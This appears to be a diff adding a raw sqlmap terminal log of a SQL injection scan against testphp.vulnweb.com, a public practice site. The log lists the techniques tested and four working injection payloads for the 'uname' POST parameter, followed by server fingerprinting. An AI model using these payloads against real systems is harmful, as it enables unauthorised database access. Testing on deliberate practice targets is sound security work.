@@ -1,0 +1,101 @@
+[01;33m        ___
+       __H__
+ ___ ___[[01;41m,[01;49m]_____ ___ ___  [01;37m{[01;90m1.10#stable[01;37m}[01;33m
+|_ -| . [[01;41m'[01;49m]     | .'| . |
+|___|_  [[01;41m([01;49m]_|_|_|__,|  _|
+      |_|V...       |_|   [0m[4;37mhttps://sqlmap.org[0m
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 16:57:33 /2026-02-24/
+
+[[36m16:57:33[0m] [[32mINFO[0m] fetched random HTTP User-Agent header value '[37mMozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:142.0) Gecko/20100101 Firefox/142.0[0m' from file '[37m/usr/share/sqlmap/data/txt/user-agents.txt[0m'
+[[36m16:57:33[0m][1m [[32;1mINFO[0m][1m testing connection to the target URL[0m
+[1mgot a 302 redirect to 'http://testphp.vulnweb.com/login.php'. Do you want to follow? [Y/n] Y
+[0m[[36m16:57:34[0m] [[32mINFO[0m] searching for forms
+[[36m16:57:38[0m] [[32mINFO[0m] found a total of 2 targets
+[1m[1/2] Form:
+POST http://testphp.vulnweb.com/userinfo.php
+POST data: uname=&pass=
+do you want to test this form? [Y/n/q] 
+> Y
+[0m[1mEdit POST data [default: uname=&pass=] (Warning: blank fields detected): uname=&pass=
+[0m[1mdo you want to fill blank fields with random values? [Y/n] Y
+[0m[[36m16:57:38[0m] [[32mINFO[0m] using '[37m/root/.local/share/sqlmap/output/results-02242026_0457pm.csv[0m' as the CSV results file in multiple targets mode
+[1mgot a 302 redirect to 'http://testphp.vulnweb.com/login.php'. Do you want to follow? [Y/n] Y
+[0m[1mredirect is a result of a POST request. Do you want to resend original POST data to a new location? [Y/n] Y
+[0m[[36m16:57:39[0m] [[32mINFO[0m] checking if the target is protected by some kind of WAF/IPS
+[[36m16:57:40[0m] [[32mINFO[0m] testing if the target URL content is stable
+[[36m16:57:46[0m] [[33mWARNING[0m] POST parameter '[37muname[0m' does not appear to be dynamic
+[[36m16:57:47[0m][1m [[32;1mINFO[0m][1m heuristic (basic) test shows that POST parameter '[37muname[0m[1m' might be injectable (possible DBMS: '[37mMySQL[0m[1m')[0m
+[[36m16:57:47[0m][1m [[32;1mINFO[0m][1m heuristic (XSS) test shows that POST parameter '[37muname[0m[1m' might be vulnerable to cross-site scripting (XSS) attacks[0m
+[[36m16:57:47[0m] [[32mINFO[0m] testing for SQL injection on POST parameter '[37muname[0m'
+[1mit looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[0m[1mfor the remaining tests, do you want to include all tests for 'MySQL' extending provided level (2) and risk (1) values? [Y/n] Y
+[0m[[36m16:57:47[0m] [[32mINFO[0m] testing '[37mAND boolean-based blind - WHERE or HAVING clause[0m'
+[[36m16:57:48[0m] [[33mWARNING[0m] reflective value(s) found and filtering out
+[[36m16:58:15[0m][1m [[32;1mINFO[0m][1m POST parameter '[37muname[0m[1m' appears to be '[37mAND boolean-based blind - WHERE or HAVING clause[0m[1m' injectable (with --string="signup here")[0m
+[[36m16:58:15[0m] [[32mINFO[0m] testing '[37mGeneric inline queries[0m'
+[[36m16:58:18[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)[0m'
+[[36m16:58:19[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)[0m'
+[[36m16:58:20[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)[0m'
+[[36m16:58:21[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)[0m'
+[[36m16:58:23[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)[0m'
+[[36m16:58:23[0m][1m [[32;1mINFO[0m][1m POST parameter '[37muname[0m[1m' is '[37mMySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)[0m[1m' injectable [0m
+[[36m16:58:23[0m] [[32mINFO[0m] testing '[37mMySQL inline queries[0m'
+[[36m16:58:25[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 stacked queries (comment)[0m'
+                                                                               [[36m16:58:25[0m] [[33mWARNING[0m] time-based comparison requires larger statistical model, please wait........ (done)
+[[36m16:58:34[0m] [[41;37mCRITICAL[0m] considerable lagging has been detected in connection response(s). Please use as high value for option '[37m--time-sec[0m' as possible (e.g. 10 or more)
+[[36m16:58:35[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 stacked queries[0m'
+[[36m16:58:35[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 stacked queries (query SLEEP - comment)[0m'
+[[36m16:58:36[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 stacked queries (query SLEEP)[0m'
+[[36m16:58:36[0m] [[32mINFO[0m] testing '[37mMySQL < 5.0.12 stacked queries (BENCHMARK - comment)[0m'
+[[36m16:58:37[0m] [[32mINFO[0m] testing '[37mMySQL < 5.0.12 stacked queries (BENCHMARK)[0m'
+[[36m16:58:38[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 AND time-based blind (query SLEEP)[0m'
+[[36m16:58:43[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 OR time-based blind (query SLEEP)[0m'
+[[36m16:58:49[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 AND time-based blind (SLEEP)[0m'
+[[36m16:58:51[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 OR time-based blind (SLEEP)[0m'
+[[36m16:58:58[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 AND time-based blind (SLEEP - comment)[0m'
+[[36m16:59:00[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 OR time-based blind (SLEEP - comment)[0m'
+[[36m16:59:01[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 AND time-based blind (query SLEEP - comment)[0m'
+[[36m16:59:01[0m] [[32mINFO[0m] testing '[37mMySQL >= 5.0.12 OR time-based blind (query SLEEP - comment)[0m'
+[[36m16:59:11[0m] [[32mINFO[0m] testing '[37mMySQL < 5.0.12 AND time-based blind (BENCHMARK)[0m'
+[[36m16:59:18[0m] [[32mINFO[0m] testing '[37mMySQL > 5.0.12 AND time-based blind (heavy query)[0m'
+[[36m17:00:18[0m][1m [[32;1mINFO[0m][1m POST parameter '[37muname[0m[1m' appears to be '[37mMySQL > 5.0.12 AND time-based blind (heavy query)[0m[1m' injectable [0m
+[[36m17:00:18[0m] [[32mINFO[0m] testing '[37mGeneric UNION query (NULL) - 1 to 20 columns[0m'
+[[36m17:00:18[0m] [[32mINFO[0m] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[[36m17:00:19[0m] [[32mINFO[0m] '[37mORDER BY[0m' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[[36m17:00:22[0m] [[32mINFO[0m] target URL appears to have 8 columns in query
+[[36m17:00:23[0m][1m [[32;1mINFO[0m][1m POST parameter '[37muname[0m[1m' is '[37mGeneric UNION query (NULL) - 1 to 20 columns[0m[1m' injectable[0m
+[1mPOST parameter 'uname' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+[0msqlmap identified the following injection point(s) with a total of 53 HTTP(s) requests:
+---
+Parameter: uname (POST)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: uname=qgem' AND 4741=4741 AND 'nZIV' LIKE 'nZIV&pass=REKL
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: uname=qgem' AND GTID_SUBSET(CONCAT(0x7171626b71,(SELECT (ELT(1013=1013,1))),0x717a706271),1013) AND 'ugzU' LIKE 'ugzU&pass=REKL
+
+    Type: time-based blind
+    Title: MySQL > 5.0.12 AND time-based blind (heavy query)
+    Payload: uname=qgem' AND 2732=(SELECT COUNT(*) FROM INFORMATION_SCHEMA.COLUMNS A, INFORMATION_SCHEMA.COLUMNS B, INFORMATION_SCHEMA.COLUMNS C WHERE 0 XOR 1) AND 'GHfM' LIKE 'GHfM&pass=REKL
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 8 columns
+    Payload: uname=qgem' UNION ALL SELECT NULL,NULL,CONCAT(0x7171626b71,0x454d486b464d7a4775436e4c53476c62725764676463706b5a4d577164616a46694547595a62706c,0x717a706271),NULL,NULL,NULL,NULL,NULL-- -&pass=REKL
+---
+[1mdo you want to exploit this SQL injection? [Y/n] Y
+[0m[[36m17:00:23[0m][1m [[32;1mINFO[0m][1m the back-end DBMS is MySQL[0m
+web server operating system: Linux Ubuntu
+web application technology: Nginx 1.19.0, PHP 5.6.40
+back-end DBMS: MySQL >= 5.6
+[1mSQL injection vulnerability has already been detected against 'testphp.vulnweb.com'. Do you want to skip further tests involving it? [Y/n] Y
+[0m[[36m17:00:28[0m] [[32mINFO[0m] skipping '[37mhttp://testphp.vulnweb.com/search.php?test=query[0m'
+[[36m17:00:28[0m] [[32mINFO[0m] you can find results of scanning in multiple targets mode inside the CSV file '[37m/root/.local/share/sqlmap/output/results-02242026_0457pm.csv[0m'
+
+[*] ending @ 17:00:28 /2026-02-24/
+
+
